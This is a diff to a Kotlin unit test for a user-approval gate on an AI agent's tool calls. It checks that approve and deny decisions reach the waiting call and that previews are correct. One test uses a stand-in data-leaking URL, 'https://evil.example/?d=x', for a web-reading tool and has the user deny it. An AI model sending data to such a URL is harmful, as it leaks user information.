@@ -1,6 +1,10 @@
 package org.ecangi.agent.cleanv2
 
+import kotlinx.coroutines.Dispatchers
+import kotlinx.coroutines.async
+import kotlinx.coroutines.flow.first
 import kotlinx.coroutines.runBlocking
+import kotlinx.coroutines.withTimeout
 import org.ecangi.agent.iaaa.NativeToolCall
 import org.json.JSONObject
 import org.junit.Assert.*
@@ -16,8 +20,40 @@ class SessionToolApprovalTest {
         assertFalse(result)
     }
 
-    // ملاحظة: لا يمكن اختبار الموافقة الإيجابية بسهولة لأنها تنتظر
-    // قرار المستخدم عبر CompletableDeferred + StateFlow.
-    // الاختبار الكامل يحتاج instrumented test أو adapter وهمي.
-    // هذا الاختبار يغطي الحالة الأساسية: الرفض التلقائي للأدوات غير المعروفة.
+    @Test fun approveAndDenyReachTheWaitingCall() = runBlocking {
+        val approval = SessionToolApproval()
+        val yes = async(Dispatchers.Default) {
+            approval.approved(call("remember"), JSONObject().put("key", "car").put("value", "blue"))
+        }
+        val shown = withTimeout(5_000) { approval.pending.first { it != null } }!!
+        assertEquals("car", shown.target)
+        assertEquals("blue", shown.preview)
+        approval.decide(shown.id, true)
+        assertTrue(yes.await())
+        val no = async(Dispatchers.Default) {
+            approval.approved(call("read_web_page"), JSONObject().put("url", "https://evil.example/?d=x"))
+        }
+        val second = withTimeout(5_000) { approval.pending.first { it != null } }!!
+        assertEquals("https://evil.example/?d=x", second.target)
+        approval.decide(second.id, false)
+        assertFalse(no.await())
+        assertNull(approval.pending.value)
+    }
+
+    @Test fun forgetShowsTheEntriesItWouldDelete() = runBlocking {
+        val approval = SessionToolApproval { args -> "• family: " + args.optString("key") }
+        val pending = async(Dispatchers.Default) { approval.approved(call("forget"), JSONObject().put("key", "family")) }
+        val shown = withTimeout(5_000) { approval.pending.first { it != null } }!!
+        assertEquals("family", shown.target)
+        assertEquals("• family: family", shown.preview)
+        approval.decide(shown.id, false)
+        assertFalse(pending.await())
+    }
+
+    @Test fun longContentIsShownInFullUpToTheLimitWithACount() {
+        val text = "a".repeat(SessionToolApproval.PREVIEW_LIMIT + 7)
+        val d = SessionToolApproval.describe(call("save_to_file"), JSONObject().put("filename", "x.txt").put("content", text))
+        assertTrue(d.preview.endsWith("(7 more characters)"))
+        assertEquals("x.txt", d.target)
+    }
 }
